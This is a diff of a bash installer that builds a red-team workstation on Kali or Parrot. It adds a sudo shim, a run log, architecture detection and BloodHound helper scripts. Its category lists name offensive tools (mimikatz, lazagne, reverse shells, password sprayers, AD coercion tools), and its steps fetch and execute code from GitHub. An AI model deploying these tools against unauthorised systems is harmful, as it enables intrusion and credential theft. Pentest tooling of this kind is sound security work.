@@ -16,6 +16,7 @@
 # ─────────────────────────────────────────────────────────────────
 
 set -uo pipefail
+ORIG_ARGS=("$@")
 
 VERSION="3.0.0"
 # Display name — change this one line to rename the tool in every
@@ -49,8 +50,6 @@ NC=$'\033[0m'
 for _a in "$@"; do
   case "$_a" in
     --no-color) NO_COLOR=1 ;;
-    --plain)    REDFORGE_PLAIN=1 ;;
-    --no-anim)  export REDFORGE_NO_ANIM=1 ;;
   esac
 done
 if [ ! -t 1 ] || [ -n "${NO_COLOR:-}" ] || [ "${TERM:-}" = "dumb" ]; then
@@ -59,37 +58,64 @@ fi
 BOLD=$'\033[1m'; MAGENTA=$'\033[0;35m'
 [ -z "$NC" ] && { BOLD=''; MAGENTA=''; }
 
-UI_ON=false
-info()  { if $UI_ON; then echo -e "${GREEN}✔${NC} $1"; else echo -e "${GREEN}[+]${NC} $1"; fi; }
-warn()  { if $UI_ON; then echo -e "${YELLOW}▲${NC} $1"; else echo -e "${YELLOW}[!]${NC} $1"; fi; }
-error() { if $UI_ON; then echo -e "${RED}✖${NC} $1"; else echo -e "${RED}[x]${NC} $1"; fi; }
-step()  { if $UI_ON; then echo -e "${CYAN}▸${NC} $1"; else echo -e "${CYAN}[*]${NC} $1"; fi; }
-skip()  { if $UI_ON; then echo -e "${DIM}• $1 — already installed, skipping${NC}"; else echo -e "${DIM}[=]${NC} $1 — already installed, skipping"; fi; }
-
-# ── Rich UI layer ───────────────────────────────────────────────
-# The renderer is a small Python/Rich program embedded at the very end
-# of this file (inside the __REDFORGE_UI_PY__ no-op heredoc). It only DRAWS —
-# every action stays in bash. If Rich/python3 is missing, output isn't
-# a terminal, NO_COLOR/--plain is set, or the renderer errors, each
-# screen falls back to the plain text version below it.
-UI_ON=false; UI_PY=""; UI_FIRST_BANNER=true; UI_FIRST_DASH=true
-ui_init() {
-  [ -t 1 ] || return 0
-  [ -z "${NO_COLOR:-}" ] && [ -z "${REDFORGE_PLAIN:-}" ] && [ "${TERM:-}" != dumb ] || return 0
-  command -v python3 >/dev/null 2>&1 || return 0
-  python3 -I -c 'import rich' 2>/dev/null || return 0
-  local self="${BASH_SOURCE[0]:-$0}" dir f
-  dir="${XDG_CACHE_HOME:-$HOME/.cache}/redforge"
-  mkdir -p "$dir" 2>/dev/null || return 0
-  f="$dir/ui-${VERSION}-$(stat -c %Y "$self" 2>/dev/null || echo 0).py"
-  if [ ! -s "$f" ]; then
-    awk '/^: <<.__REDFORGE_UI_PY__.$/{p=1;next} /^__REDFORGE_UI_PY__$/{p=0} p' "$self" > "$f.tmp" 2>/dev/null && mv -f "$f.tmp" "$f" 2>/dev/null
-    find "$dir" -maxdepth 1 -name 'ui-*.py' ! -name "$(basename "$f")" -delete 2>/dev/null
-  fi
-  [ -s "$f" ] || return 0
-  UI_PY="$f"; UI_ON=true
+# ── sudo shim ────────────────────────────────────────────────────
+# Every privileged call in this file goes through `sudo`. This function:
+#  - makes apt/apt-get/dpkg non-interactive (no debconf or needrestart
+#    prompt can hang a run, and old config files are kept) and makes apt wait
+#    up to 5 min for a busy dpkg lock instead of failing at once;
+#  - when already root, just runs the command (no sudo binary needed).
+# Flags (sudo -v, -n, -u …) go straight to the real sudo. It is exported so
+# `bash -c '… sudo apt-get …'` steps get the same behaviour.
+sudo() {
+  case "${1:-}" in
+    -*) command sudo "$@"; return ;;
+    apt-get|apt)
+      local c="$1"; shift
+      set -- env DEBIAN_FRONTEND=noninteractive NEEDRESTART_MODE=a "$c" \
+        -o DPkg::Lock::Timeout=300 -o Dpkg::Options::=--force-confdef -o Dpkg::Options::=--force-confold "$@" ;;
+    dpkg) set -- env DEBIAN_FRONTEND=noninteractive NEEDRESTART_MODE=a "$@" ;;
+  esac
+  if [ "$(id -u)" -eq 0 ]; then "$@"; else command sudo "$@"; fi
 }
-ui() { python3 -I "$UI_PY" "$@" 2>/dev/null; }
+export -f sudo
+
+# ── run log ──────────────────────────────────────────────────────
+# Created on the first real (non-dry-run) step: ~/redforge-logs/redforge-<time>.log.
+# Every step's result and captured output goes in, plus every info/warn/error line.
+RF_LOG=""
+RUN_FAILED=()
+rf_log_open() {
+  [ -n "$RF_LOG" ] && return 0
+  [ "$DRY_RUN" = true ] && return 0
+  local d="$HOME/redforge-logs"
+  mkdir -p "$d" 2>/dev/null || return 0
+  RF_LOG="$d/redforge-$(date +%Y%m%d-%H%M%S).log"
+  if ! printf '# RedForge %s — %s — %s\n' "$VERSION" "$(date -Is)" "$(distro_label 2>/dev/null)" > "$RF_LOG" 2>/dev/null; then RF_LOG=""; fi
+}
+rf_log() { [ -n "$RF_LOG" ] && printf '%s\n' "$*" >> "$RF_LOG"; return 0; }
+rf_log_notice() { [ -n "$RF_LOG" ] && echo -e "${DIM}Log: ${RF_LOG}${NC}"; return 0; }
+
+# Wait (up to 5 min) for another package manager to release the dpkg/apt locks —
+# fresh VMs often have unattended-upgrades or PackageKit running at first boot.
+apt_wait_lock() {
+  [ "$DRY_RUN" = true ] && return 0
+  command -v fuser >/dev/null 2>&1 || return 0
+  local i=0 locks="/var/lib/dpkg/lock-frontend /var/lib/dpkg/lock /var/lib/apt/lists/lock /var/cache/apt/archives/lock"
+  while sudo fuser $locks >/dev/null 2>&1; do
+    [ "$i" -eq 0 ] && warn "Another package manager (unattended-upgrades/PackageKit/apt) holds the lock — waiting up to 5 min…"
+    i=$((i + 1))
+    [ "$i" -gt 60 ] && { warn "Still locked after 5 min — continuing anyway."; return 1; }
+    sleep 5
+  done
+  return 0
+}
+
+info()  { echo -e "${GREEN}[+]${NC} $1"; rf_log "[+] $1"; }
+warn()  { echo -e "${YELLOW}[!]${NC} $1"; rf_log "[!] $1"; }
+error() { echo -e "${RED}[x]${NC} $1"; rf_log "[x] $1"; }
+step()  { echo -e "${CYAN}[*]${NC} $1"; rf_log "[*] $1"; }
+skip()  { echo -e "${DIM}[=]${NC} $1 — already installed, skipping"; }
+
 # Rows for the renderer are \x1f-separated so descriptions can contain | or :
 _US=$'\x1f'
 tool_state_code() {
@@ -100,7 +126,12 @@ tool_state_code() {
   else echo missing; fi
 }
 tool_version_plain() {
-  case "$1" in impacket_stable) imp_ver_stable ;; impacket) imp_ver_latest ;; esac
+  case "$1" in
+    impacket_stable) imp_ver_stable ;;
+    impacket)        imp_ver_latest ;;
+    remmina)         rdp_ver_remmina ;;
+    xfreerdp3)       rdp_ver_xfreerdp3 ;;
+  esac
 }
 
 # ── Distro detection — Kali and Parrot Security are both Debian-  ──
@@ -151,6 +182,25 @@ distro_check_label() {
   else
     echo "✘ $(distro_label) (not Kali/Parrot)"
   fi
+}
+
+# ── CPU architecture — prebuilt binaries are chosen per arch ────
+# ARCH_DEB is Debian's name (amd64/arm64/armhf/i386); ARCH_UNAME is uname -m style.
+# REDFORGE_ARCH=arm64 overrides detection (for testing the selection logic only).
+ARCH_DEB="${REDFORGE_ARCH:-$(dpkg --print-architecture 2>/dev/null || echo amd64)}"
+case "$ARCH_DEB" in
+  amd64) ARCH_UNAME=x86_64 ;;
+  arm64) ARCH_UNAME=aarch64 ;;
+  armhf) ARCH_UNAME=armv7l ;;
+  *)     ARCH_UNAME="$ARCH_DEB" ;;
+esac
+export ARCH_DEB ARCH_UNAME
+# arch_need <Tool> <what to do instead> <arch>...  — returns 1 (after saying why) when this CPU isn't supported
+arch_need() {
+  local tool="$1" hint="$2" a; shift 2
+  for a in "$@"; do [ "$a" = "$ARCH_DEB" ] && return 0; done
+  skipn "$tool (no prebuilt $ARCH_DEB build — $hint)"
+  return 1
 }
 
 # ── Bare-metal vs VM detection — feeds the 'optimize' category's   ──
@@ -230,18 +280,7 @@ container_summary() {
   echo "$d · $p"
 }
 
-banner() {
-  if $UI_ON; then
-    local anim=0 ok=0
-    $UI_FIRST_BANNER && anim=1; UI_FIRST_BANNER=false
-    [ "$DISTRO_SUPPORTED" = true ] && ok=1
-    ui banner app="$APP_NAME" version="$VERSION" system="$(distro_label)" system_ok=$ok \
-       virt="$(virt_label)" engines="$(container_summary)${IN_CONTAINER:+ · inside $IN_CONTAINER}" \
-       dry="$([ "$DRY_RUN" = true ] && echo 1 || echo 0)" anim=$anim \
-       tip="Tip: run 'sudo apt update && sudo apt upgrade' yourself first — this script won't." && return 0
-  fi
-  banner_plain
-}
+banner() { banner_plain; }
 banner_plain() {
   echo -e "
 ${BRAND}${BOLD}  ▌ ${APP_NAME^^}${NC}  ${DIM}red team workstation forge${NC}  ${BOLD}v${VERSION}${NC}"
@@ -274,16 +313,6 @@ spinner() {
     fi
     return "$rc"
   fi
-  if $UI_ON; then
-    local t0=$SECONDS
-    ui spin "$msg" "$pid"
-    wait "$pid"; local rc=$?
-    local el=$((SECONDS - t0)) es=""
-    [ "$el" -ge 2 ] && es=" ${DIM}(${el}s)${NC}"
-    if [ $rc -eq 0 ]; then echo -e "${GREEN}✔${NC} ${msg} — done${es}"
-    else echo -e "${RED}✖${NC} ${msg} — failed${es}"; fi
-    return $rc
-  fi
   local frames='⠋⠙⠹⠸⠼⠴⠦⠧⠇⠏'
   local i=0
   tput civis 2>/dev/null || true
@@ -311,10 +340,15 @@ run_step() {
   local pid=$!
   spinner "$pid" "$msg"
   local rc=$?
+  rf_log_open
   if [ $rc -ne 0 ]; then
     echo -e "${RED}--- output from failed step ---${NC}"
     cat "$logfile"
     echo -e "${RED}-------------------------------${NC}"
+    RUN_FAILED+=("$msg")
+    rf_log "[$(date +%T)] FAIL  $msg"; rf_log "$(cat "$logfile")"; rf_log "-----"
+  else
+    rf_log "[$(date +%T)] OK    $msg"; rf_log "$(tail -n 200 "$logfile")"
   fi
   rm -f "$logfile"
   return $rc
@@ -427,7 +461,7 @@ _SUDO_KEEPALIVE_PID=""
 ensure_sudo() {
   [ "$DRY_RUN" = true ] && return 0
   [ -n "$_SUDO_OK" ] && return 0
-  if [ "$(id -u)" -eq 0 ] || ! command -v sudo &>/dev/null; then
+  if [ "$(id -u)" -eq 0 ] || [ -z "$(type -P sudo)" ]; then
     _SUDO_OK=1
     return 0
   fi
@@ -479,7 +513,7 @@ is_installed_pipx() {
   local want list
   want="$(printf '%s' "$1" | tr '[:upper:]' '[:lower:]' | sed -E 's/[._-]+/-/g')"
   list="$(pipx list --short 2>/dev/null | awk '{print $1}' | tr '[:upper:]' '[:lower:]' | sed -E 's/[._-]+/-/g')"
-  printf '%s\n' "$list" | grep -qx "$want"
+  grep -qx "$want" <<<"$list"
 }
 is_installed_cmd()  { command -v "$1" &>/dev/null; }
 is_installed_file() { [ -e "$1" ]; }
@@ -622,15 +656,32 @@ summary_record() {
   fi
 }
 
-print_summary() {
-  if $UI_ON; then
-    if [ "$DRY_RUN" = true ]; then
-      ui summary dry=1 planned="${#_SUMMARY_PLANNED[@]}" skipped="${#_SUMMARY_SKIPPED[@]}" </dev/null && return 0
-    else
-      printf '%s\n' "${_SUMMARY_FAILED[@]:-}" | ui summary installed="${#_SUMMARY_INSTALLED[@]}" \
-        skipped="${#_SUMMARY_SKIPPED[@]}" actions="${#_SUMMARY_ACTION[@]}" failed="${#_SUMMARY_FAILED[@]}" && return 0
-    fi
+# Call before a multi-step run so every tool install is tallied for run_report.
+report_begin() { RUN_FAILED=(); _SUMMARY_ACTIVE=1; summary_reset; }
+
+# Report for multi-step runs (newvm, fix-missing, my-toolset): tool counts,
+# any failed steps, and the log path. Returns 1 if anything failed.
+run_report() {
+  local rc=0 f
+  if [ $(( ${#_SUMMARY_INSTALLED[@]} + ${#_SUMMARY_SKIPPED[@]} + ${#_SUMMARY_FAILED[@]} + ${#_SUMMARY_ACTION[@]} + ${#_SUMMARY_PLANNED[@]} )) -gt 0 ]; then
+    print_summary
   fi
+  if [ "${#RUN_FAILED[@]}" -gt 0 ]; then
+    rc=1
+    warn "${#RUN_FAILED[@]} step(s) failed:"
+    for f in "${RUN_FAILED[@]}"; do echo -e "      ${RED}•${NC} $f"; done
+  fi
+  [ "${#_SUMMARY_FAILED[@]}" -gt 0 ] && rc=1
+  if [ -n "$RF_LOG" ]; then
+    info "Full log (every step + captured output): $RF_LOG"
+  fi
+  _SUMMARY_ACTIVE=""
+  pins_report_unverified
+  [ "$rc" -eq 1 ] && echo -e "  ${DIM}Re-running is safe — finished items are skipped, so it only retries what failed.${NC}"
+  return $rc
+}
+
+print_summary() {
   local line="────────────────────────────────────────────────────"
   echo ""
   echo -e "${CYAN}${line}${NC}"
@@ -672,14 +723,13 @@ print_summary() {
 declare -A TOOL_NAME
 declare -A TOOL_DESC
 
-CATEGORY_KEYS=(osint webapp phishing ad privesc cracking c2 pivot recon web winpostex cloud opsec system optimize)
+CATEGORY_KEYS=(osint webapp phishing ad privesc c2 pivot recon web winpostex cloud opsec system optimize)
 declare -A CATEGORY_LABEL=(
   [osint]="OSINT"
   [webapp]="Web App Pentesting"
   [phishing]="Phishing"
   [ad]="Active Directory Tools"
   [privesc]="Privilege Escalation"
-  [cracking]="Password Cracking"
   [c2]="Command & Control / Shells"
   [pivot]="Pivoting & Tunneling"
   [recon]="Reconnaissance & Scanning"
@@ -691,19 +741,18 @@ declare -A CATEGORY_LABEL=(
   [optimize]="System Optimization (VM/Bare-Metal)"
 )
 declare -A CATEGORY_TOOLS=(
-  [osint]="theharvester spiderfoot amass sherlock maigret ghunt recon_ng dnsrecon sublist3r metagoofil exiftool holehe h8mail shodan_cli bbot subfinder breach_parse"
-  [webapp]="burpsuite ffuf sqlmap nuclei feroxbuster wpscan nikto wfuzz whatweb testssl commix arjun jwt_tool xsstrike wafw00f whatwaf webtech webanalyze joomscan cmsmap sslyze"
+  [osint]="theharvester amass sherlock maigret ghunt sublist3r metagoofil holehe h8mail shodan_cli bbot subfinder breach_parse"
+  [webapp]="ffuf sqlmap nuclei httpx katana feroxbuster wfuzz testssl arjun jwt_tool xsstrike webanalyze cmsmap sslyze"
   [phishing]="gophish"
-  [ad]="impacket_stable impacket bloodhound bloodhound_cli bloodhound_py bloodbash bloodyad certipy_ad asrepcatcher ldapdomaindump group3r adrecon adpathfinder netexec sccmsecrets pre2k prenum invoke_pre2kspray bofhound adexplorersnapshot pkinit_tools pywhisker targeted_kerberoast timeroast inveigh domain_password_spray adscan_pro responder coercer kerbrute enum4linux_ng sharphound rusthound soaphound soapy adwsdomaindump rubeus smbmap windapsearch mitm6 trevorspray pypykatz lsassy donpapi hekatomb powersploit nishang powermad pyldapsearch petitpotam krbrelayx spoolsample dfscoerce shadowcoerce webclientservicescanner plumhound pingcastle sharpldapmonitor sccmhound sift certify forgecert stifle adcspwn add_altsecidmapping whisker zerologon printnightmare nopac sam_the_admin sharpsccm pxethief cmloot dsinternals adcstemplate"
+  [ad]="impacket_stable impacket bloodhound bloodhound_ctl bloodhound_cli bloodhound_py bloodbash bloodyad certipy_ad asrepcatcher ldapdomaindump adidnsdump group3r adrecon adpathfinder netexec sccmsecrets pre2k prenum invoke_pre2kspray bofhound adexplorersnapshot pkinit_tools pywhisker targeted_kerberoast timeroast inveigh domain_password_spray coercer kerbrute enum4linux_ng sharphound rusthound soaphound soapy adwsdomaindump rubeus smbmap windapsearch mitm6 trevorspray pypykatz lsassy donpapi hekatomb powersploit nishang powermad pyldapsearch petitpotam krbrelayx spoolsample dfscoerce shadowcoerce webclientservicescanner plumhound pingcastle sharpldapmonitor sccmhound sift certify forgecert stifle adcspwn add_altsecidmapping whisker nopac sam_the_admin sharpsccm pxethief cmloot dsinternals adcstemplate"
   [privesc]="peass_ng pspy linux_exploit_suggester seatbelt privesccheck printspoofer rawcopy set_userrights"
-  [cracking]="hashcat john"
-  [c2]="penelope sliver rlwrap php_reverse_shell netcat64 chisel donut evilginx metasploit evil_winrm pypsrp hydra crowbar autoblue sticky_keys_slayer"
-  [pivot]="ligolo_ng rdp2tcp"
-  [recon]="naabu gobuster dirsearch nbtscan smb_killer udpz nmap rustscan nessus clair_scanner dnscan nfsshell ikeforce"
+  [c2]="penelope sliver rlwrap php_reverse_shell netcat64 chisel donut evilginx pypsrp hydra crowbar"
+  [pivot]="ligolo_ng rdp2tcp remmina xfreerdp3"
+  [recon]="naabu masscan gobuster dirsearch smb_killer udpz rustscan nessus"
   [web]="updog"
-  [winpostex]="mimikatz lazagne juicypotatong sysinternals"
+  [winpostex]="mimikatz lazagne sysinternals"
   [cloud]="aws_cli pacu"
-  [opsec]="redwarden mangle proxychains_ng kali_undercover"
+  [opsec]="proxychains_ng"
   [system]="sublime_text terminator system_update"
   [optimize]="vm_guest_tools disable_power_mgmt silence_pcbeep"
 )
@@ -737,6 +786,8 @@ tool_version_suffix() {
   case "$1" in
     impacket_stable) v="$(imp_ver_stable)" ;;
     impacket)        v="$(imp_ver_latest)" ;;
+    remmina)         v="$(rdp_ver_remmina)" ;;
+    xfreerdp3)       v="$(rdp_ver_xfreerdp3)" ;;
   esac
   [ -n "$v" ] && printf ' %s(v%s)%s' "$DIM" "$v" "$NC"
 }
@@ -846,16 +897,16 @@ install_bloodhound() {
 
   if apt-cache show bloodhound &>/dev/null; then
     dry_or_run "Installing bloodhound" sudo apt-get install -y -qq bloodhound
-    info "Run 'sudo bloodhound-cli install' to finish setup, then 'sudo bloodhound-cli start'."
+    info "Kali/Parrot apt package: run 'sudo bloodhound-setup' once (neo4j + postgres first-run), then 'sudo bloodhound' to start. UI: http://localhost:8080/ui/login"
     return 0
   fi
 
-  warn "'bloodhound' isn't packaged for this distro (common on Parrot) — using the official docker-compose quickstart instead."
+  warn "'bloodhound' isn't in this distro's apt repos (Kali and Parrot both ship it — other Debian derivatives may not) — using the official docker-compose quickstart instead."
   choose_container_engine
   check_tool curl curl
   ensure_dir "$TOOLS_DIR/bloodhound-ce"
   dry_or_run "Downloading BloodHound CE docker-compose.yml" bash -c \
-    "curl -fsSL https://ghst.ly/getbhce -o '$TOOLS_DIR/bloodhound-ce/docker-compose.yml'"
+    "rf_dl https://raw.githubusercontent.com/SpecterOps/BloodHound/main/examples/docker-compose/docker-compose.yml '$TOOLS_DIR/bloodhound-ce/docker-compose.yml'" || return 1
   dry_or_run "Pulling BloodHound CE images (${_bh_engine})" bash -c \
     "cd '$TOOLS_DIR/bloodhound-ce' && ${_bh_compose} pull"
   dry_or_run "Starting BloodHound CE (${_bh_engine})" bash -c \
@@ -864,16 +915,64 @@ install_bloodhound() {
   echo "    cd '$TOOLS_DIR/bloodhound-ce' && ${_bh_compose} logs bloodhound | grep -i password"
 }
 
+TOOL_NAME[bloodhound_ctl]="BloodHound Control Scripts"
+TOOL_DESC[bloodhound_ctl]="bloodhound-stop/-restart/-status wrappers in ~/.local/bin — the apt 'bloodhound' package ships only start + first-run setup, no stop/status of its own."
+TOOL_CHECK[bloodhound_ctl]="file:$HOME/.local/bin/bloodhound-status"
+install_bloodhound_ctl() {
+  is_installed_file "$HOME/.local/bin/bloodhound-status" && { skip "BloodHound Control Scripts"; return 0; }
+  ensure_dir "$HOME/.local/bin"
+  if [ "$DRY_RUN" = true ]; then
+    echo -e "${DIM}[dry-run]${NC} would write bloodhound-stop/-restart/-status to $HOME/.local/bin"
+    return 0
+  fi
+  cat > "$HOME/.local/bin/bloodhound-stop" <<'EOF'
+#!/bin/bash
+if [ "$(id -u)" -ne 0 ]; then exec sudo "$0" "$@"; fi
+echo " Stopping bhapi..."; pkill -f '/bhapi' && echo "  stopped" || echo "  not running"
+echo " Stopping neo4j..."; neo4j stop || true
+echo " Done. PostgreSQL left running (systemctl stop postgresql to stop it too)."
+EOF
+  cat > "$HOME/.local/bin/bloodhound-restart" <<'EOF'
+#!/bin/bash
+if [ "$(id -u)" -ne 0 ]; then exec sudo "$0" "$@"; fi
+pkill -f '/bhapi' 2>/dev/null; sleep 1
+exec bloodhound
+EOF
+  cat > "$HOME/.local/bin/bloodhound-status" <<'EOF'
+#!/bin/bash
+if [ "$(id -u)" -ne 0 ]; then exec sudo "$0" "$@"; fi
+echo "== neo4j ==";    neo4j status 2>/dev/null || echo "  not running"
+echo "== bhapi ==";    pgrep -af bhapi || echo "  not running"
+echo "== postgres =="; systemctl is-active postgresql
+printf "== UI :8080 == "; curl -s -o /dev/null -w "HTTP %{http_code}\n" http://127.0.0.1:8080/ui/login
+ss -tlnp | grep -E ':8080|:7474|:7687|:5432'
+EOF
+  chmod +x "$HOME/.local/bin/bloodhound-stop" "$HOME/.local/bin/bloodhound-restart" "$HOME/.local/bin/bloodhound-status"
+  info "Added: bloodhound-stop, bloodhound-restart, bloodhound-status (~/.local/bin)"
+}
+
+TOOL_NAME[adidnsdump]="adidnsdump"
+TOOL_DESC[adidnsdump]="Dumps AD-integrated DNS zones over LDAP — finds internal hostnames DNS recon alone would miss."
+TOOL_CHECK[adidnsdump]="pipx:adidnsdump cmd:adidnsdump"
+install_adidnsdump() {
+  is_installed_pipx adidnsdump && { skip "adidnsdump"; return 0; }
+  is_installed_cmd adidnsdump && { skip "adidnsdump"; return 0; }
+  check_tool pipx pipx
+  dry_or_run "Installing adidnsdump via pipx" pipx install adidnsdump
+  info "Run 'adidnsdump -u <domain>\\\\<user> -p <pass> <dc-ip>' to dump the zone."
+}
+
 TOOL_NAME[bloodhound_cli]="BloodHound CLI"
 TOOL_DESC[bloodhound_cli]="Official CLI for managing a self-hosted BloodHound Community Edition deployment."
 TOOL_CHECK[bloodhound_cli]="file:$TOOLS_DIR/bloodhound-cli/bloodhound-cli"
 install_bloodhound_cli() {
   is_installed_file "$TOOLS_DIR/bloodhound-cli/bloodhound-cli" && { skip "BloodHound CLI"; return 0; }
+  arch_need "BloodHound CLI" "use the bloodhound package / docker compose instead" amd64 arm64 || return 0
   ensure_dir "$TOOLS_DIR/bloodhound-cli"
   dry_or_run "Downloading bloodhound-cli" bash -c \
-    "wget -q -O '$TOOLS_DIR/bloodhound-cli/bloodhound-cli-linux-amd64.tar.gz' https://github.com/SpecterOps/bloodhound-cli/releases/latest/download/bloodhound-cli-linux-amd64.tar.gz"
+    "rf_wget -q -O '$TOOLS_DIR/bloodhound-cli/bloodhound-cli-linux-${ARCH_DEB}.tar.gz' https://github.com/SpecterOps/bloodhound-cli/releases/latest/download/bloodhound-cli-linux-${ARCH_DEB}.tar.gz" || return 1
   dry_or_run "Extracting bloodhound-cli" bash -c \
-    "tar -xzf '$TOOLS_DIR/bloodhound-cli/bloodhound-cli-linux-amd64.tar.gz' -C '$TOOLS_DIR/bloodhound-cli' && chmod +x '$TOOLS_DIR/bloodhound-cli/bloodhound-cli'"
+    "tar -xzf '$TOOLS_DIR/bloodhound-cli/bloodhound-cli-linux-${ARCH_DEB}.tar.gz' -C '$TOOLS_DIR/bloodhound-cli' && chmod +x '$TOOLS_DIR/bloodhound-cli/bloodhound-cli'"
   info "Binary at: $TOOLS_DIR/bloodhound-cli/bloodhound-cli (symlink to /usr/local/bin if you want it on PATH)"
 }
 
@@ -893,7 +992,7 @@ install_bloodbash() {
   is_installed_pipx bloodbash && { skip "BloodBash"; return 0; }
   is_installed_cmd bloodbash && { skip "BloodBash"; return 0; }
   check_tool pipx pipx
-  dry_or_run "Installing BloodBash via pipx" pipx install git+https://github.com/DotNetRussell/BloodBash
+  dry_or_run "Installing BloodBash via pipx" pipx install "$(rf_git_spec https://github.com/DotNetRussell/BloodBash)"
 }
 
 TOOL_NAME[bloodyad]="BloodyAD"
@@ -921,7 +1020,7 @@ install_asrepcatcher() {
   is_installed_pipx ASRepCatcher && { skip "ASRepCatcher"; return 0; }
   is_installed_cmd asrepcatcher && { skip "ASRepCatcher"; return 0; }
   check_tool pipx pipx
-  dry_or_run "Installing ASRepCatcher via pipx" pipx install git+https://github.com/Yaxxine7/ASRepCatcher
+  dry_or_run "Installing ASRepCatcher via pipx" pipx install "$(rf_git_spec https://github.com/Yaxxine7/ASRepCatcher)"
 }
 
 TOOL_NAME[ldapdomaindump]="ldapdomaindump"
@@ -949,7 +1048,7 @@ install_sccmsecrets() {
   is_installed_file "$TOOLS_DIR/SCCMSecrets/.venv" && { skip "SCCMSecrets.py"; return 0; }
   check_tool git git
   ensure_dir "$TOOLS_DIR"
-  dry_or_run "Cloning SCCMSecrets.py" git clone --quiet https://github.com/synacktiv/SCCMSecrets.git "$TOOLS_DIR/SCCMSecrets"
+  dry_or_run "Cloning SCCMSecrets.py" rf_clone --quiet https://github.com/synacktiv/SCCMSecrets.git "$TOOLS_DIR/SCCMSecrets" || return 1
   ensure_py_venv
   dry_or_run "Creating venv for SCCMSecrets.py" python3 -m venv "$TOOLS_DIR/SCCMSecrets/.venv"
   dry_or_run "Installing SCCMSecrets.py requirements" bash -c \
@@ -965,7 +1064,7 @@ install_pre2k() {
   check_tool git git
   check_tool pipx pipx
   ensure_dir "$TOOLS_DIR"
-  dry_or_run "Cloning Pre2k" git clone --quiet https://github.com/garrettfoster13/pre2k.git "$TOOLS_DIR/pre2k"
+  dry_or_run "Cloning Pre2k" rf_clone --quiet https://github.com/garrettfoster13/pre2k.git "$TOOLS_DIR/pre2k" || return 1
   dry_or_run "Installing Pre2k via pipx" bash -c "cd '$TOOLS_DIR/pre2k' && pipx install ."
 }
 
@@ -986,7 +1085,7 @@ install_pkinit_tools() {
   ensure_dir "$HOME/.local/bin"
   for f in gettgtpkinit.py getnthash.py gets4uticket.py; do
     dry_or_run "Downloading ${f}" bash -c \
-      "wget -q -O '$HOME/.local/bin/${f}' https://raw.githubusercontent.com/dirkjanm/PKINITtools/refs/heads/master/${f} && chmod +x '$HOME/.local/bin/${f}'"
+      "rf_wget -q -O '$HOME/.local/bin/${f}' https://raw.githubusercontent.com/dirkjanm/PKINITtools/refs/heads/master/${f} && chmod +x '$HOME/.local/bin/${f}'" || return 1
   done
 }
 
@@ -997,7 +1096,7 @@ install_pywhisker() {
   is_installed_file "$HOME/.local/bin/pywhisker.py" && { skip "pywhisker"; return 0; }
   ensure_dir "$HOME/.local/bin"
   dry_or_run "Downloading pywhisker.py" bash -c \
-    "wget -q -O '$HOME/.local/bin/pywhisker.py' https://raw.githubusercontent.com/ShutdownRepo/pywhisker/refs/heads/main/pywhisker/pywhisker.py && chmod +x '$HOME/.local/bin/pywhisker.py'"
+    "rf_wget -q -O '$HOME/.local/bin/pywhisker.py' https://raw.githubusercontent.com/ShutdownRepo/pywhisker/refs/heads/main/pywhisker/pywhisker.py && chmod +x '$HOME/.local/bin/pywhisker.py'" || return 1
 }
 
 TOOL_NAME[targeted_kerberoast]="targetedKerberoast"
@@ -1007,7 +1106,7 @@ install_targeted_kerberoast() {
   is_installed_file "$HOME/.local/bin/targetedKerberoast.py" && { skip "targetedKerberoast"; return 0; }
   ensure_dir "$HOME/.local/bin"
   dry_or_run "Downloading targetedKerberoast.py" bash -c \
-    "wget -q -O '$HOME/.local/bin/targetedKerberoast.py' https://raw.githubusercontent.com/ShutdownRepo/targetedKerberoast/refs/heads/main/targetedKerberoast.py && chmod +x '$HOME/.local/bin/targetedKerberoast.py'"
+    "rf_wget -q -O '$HOME/.local/bin/targetedKerberoast.py' https://raw.githubusercontent.com/ShutdownRepo/targetedKerberoast/refs/heads/main/targetedKerberoast.py && chmod +x '$HOME/.local/bin/targetedKerberoast.py'" || return 1
 }
 
 TOOL_NAME[inveigh]="Inveigh"
@@ -1017,7 +1116,7 @@ install_inveigh() {
   is_installed_file "$TOOLS_DIR/Inveigh/.git" && { skip "Inveigh"; return 0; }
   check_tool git git
   ensure_dir "$TOOLS_DIR"
-  dry_or_run "Cloning Inveigh" git clone --quiet https://github.com/Kevin-Robertson/Inveigh "$TOOLS_DIR/Inveigh"
+  dry_or_run "Cloning Inveigh" rf_clone --quiet https://github.com/Kevin-Robertson/Inveigh "$TOOLS_DIR/Inveigh" || return 1
   info "Inveigh is a Windows tool — copy the repo's compiled binary or .ps1 to your target/relay Windows host."
 }
 
@@ -1028,27 +1127,7 @@ install_domain_password_spray() {
   is_installed_file "$TOOLS_DIR/windows-scripts/DomainPasswordSpray.ps1" && { skip "DomainPasswordSpray"; return 0; }
   ensure_dir "$TOOLS_DIR/windows-scripts"
   dry_or_run "Downloading DomainPasswordSpray.ps1" bash -c \
-    "wget -q -O '$TOOLS_DIR/windows-scripts/DomainPasswordSpray.ps1' https://raw.githubusercontent.com/dafthack/DomainPasswordSpray/master/DomainPasswordSpray.ps1"
-}
-
-TOOL_NAME[adscan_pro]="ADScan Pro"
-TOOL_DESC[adscan_pro]="Automated AD scanning/enumeration tool with its own install+start lifecycle on top of the pipx package."
-TOOL_CHECK[adscan_pro]="pipx:adscan"
-install_adscan_pro() {
-  is_installed_pipx adscan && { skip "ADScan Pro"; return 0; }
-  check_tool pipx pipx
-  dry_or_run "Installing ADScan Pro via pipx" pipx install adscan
-  dry_or_run "Running 'adscan install' (initial setup)" adscan install
-  info "Run 'adscan start' yourself when you're ready to launch it."
-  info "Full guide: https://adscanpro.com/docs"
-}
-
-TOOL_NAME[responder]="Responder"
-TOOL_DESC[responder]="LLMNR/NBT-NS/mDNS poisoner — captures NTLMv2 hashes from broadcast name-resolution traffic."
-TOOL_CHECK[responder]="apt:responder"
-install_responder() {
-  is_installed_apt responder && { skip "Responder"; return 0; }
-  apt_install responder "https://github.com/lgandx/Responder (git clone + run Responder.py)"
+    "rf_wget -q -O '$TOOLS_DIR/windows-scripts/DomainPasswordSpray.ps1' https://raw.githubusercontent.com/dafthack/DomainPasswordSpray/master/DomainPasswordSpray.ps1" || return 1
 }
 
 TOOL_NAME[coercer]="Coercer"
@@ -1069,7 +1148,7 @@ install_kerbrute() {
     return 0
   fi
   check_tool go golang-go
-  dry_or_run "Installing kerbrute via go install" go install github.com/ropnop/kerbrute@latest
+  dry_or_run "Installing kerbrute via go install" go install "$(rf_go_spec github.com/ropnop/kerbrute)"
   if ! grep -q 'HOME/go/bin' "$HOME/.zshrc" 2>/dev/null; then
